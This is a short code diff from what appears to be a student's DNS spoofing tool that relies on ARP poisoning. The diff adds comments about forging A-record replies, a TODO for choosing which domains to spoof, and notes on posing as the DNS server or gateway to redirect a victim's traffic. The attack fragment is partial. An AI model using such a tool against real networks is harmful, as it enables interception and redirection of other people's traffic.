@@ -41,7 +41,9 @@ import arp_poisoning
 # In this way i can beat the DoT. ofc assuming no rate limiting and IDS alerts are
 # not important.
 
-
+# Here i send the DNS resolution for IPv4 since i am sending an A record. Can also send
+# AAAA records for IPv6 but imo it is find if it stays at only A records.
+# TODO: implement a way for the user to specify only which domains to spoof.
 def dns_callback(packet, ip_to_redirect_to, victim_IP):
     if packet.haslayer(DNS) and packet[DNS].qr == 0 and packet[IP].src == victim_IP:
         query = packet[DNS]
@@ -71,7 +73,7 @@ def dns_callback(packet, ip_to_redirect_to, victim_IP):
 # inLAN: I have to pretend to be the DNS server
 # outLAN: I have to pretend to be the gateway and then i have to redirect the outgoing
 # traffic which i want to permit. If i dont formard the things the victim will never be
-# able to access the poisoned ip. SO i have to forward some of the trafic to the actual
+# able to access the poisoned ip. So i have to forward some of the trafic to the actual
 # gateway.
 def dns_spoofing(dns_conf):
     # Poison continuously in the background.
